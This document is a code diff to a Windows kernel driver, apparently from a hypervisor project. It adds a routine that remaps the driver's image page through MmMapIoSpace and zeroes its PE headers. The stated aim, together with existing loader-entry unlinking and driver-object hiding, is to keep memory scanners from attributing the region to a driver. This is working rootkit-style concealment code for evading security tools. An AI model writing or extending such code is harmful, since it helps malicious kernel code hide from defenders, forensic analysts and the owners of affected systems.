@@ -93,6 +93,29 @@ static NTSTATUS StealthHideModule(PDRIVER_OBJECT DriverObject)
     return STATUS_SUCCESS;
 }
 
+// Zero the in-memory PE headers of the loaded image. With the module entry
+// unlinked, the MZ/PE signature at the image base is what memory scanners
+// key on to attribute the region to a driver. The page is mapped through
+// MmMapIoSpace so the read-only header protection of the original mapping is
+// irrelevant; nothing in the kernel reads a running driver's headers, and the
+// unload path works from the loader entry, not the image.
+static NTSTATUS StealthScrubImageHeaders(PDRIVER_OBJECT DriverObject)
+{
+    PHYSICAL_ADDRESS pa;
+    PVOID mapping;
+    if (DriverObject->DriverStart == NULL ||
+        DriverObject->DriverSize < PAGE_SIZE) {
+        return STATUS_NOT_FOUND;
+    }
+    pa = MmGetPhysicalAddress(DriverObject->DriverStart);
+    if (pa.QuadPart == 0) { return STATUS_NOT_FOUND; }
+    mapping = MmMapIoSpace(pa, PAGE_SIZE, MmNonCached);
+    if (mapping == NULL) { return STATUS_INSUFFICIENT_RESOURCES; }
+    RtlZeroMemory(mapping, PAGE_SIZE);
+    MmUnmapIoSpace(mapping, PAGE_SIZE);
+    return STATUS_SUCCESS;
+}
+
 static NTSTATUS StealthHideDriverObject(PDRIVER_OBJECT DriverObject)
 {
     UNICODE_STRING name = RTL_CONSTANT_STRING(L"\\Driver");
@@ -134,6 +157,11 @@ NTSTATUS StealthHideDriver(PDRIVER_OBJECT DriverObject)
     NTSTATUS status = StealthHideModule(DriverObject);
     if (!NT_SUCCESS(status)) {
         HV_ERROR("STEALTH: loader-entry unlink failed 0x%08lX\n", (ULONG)status);
+        return status;
+    }
+    status = StealthScrubImageHeaders(DriverObject);
+    if (!NT_SUCCESS(status)) {
+        HV_ERROR("STEALTH: image-header scrub failed 0x%08lX\n", (ULONG)status);
         return status;
     }
     status = StealthHideDriverObject(DriverObject);
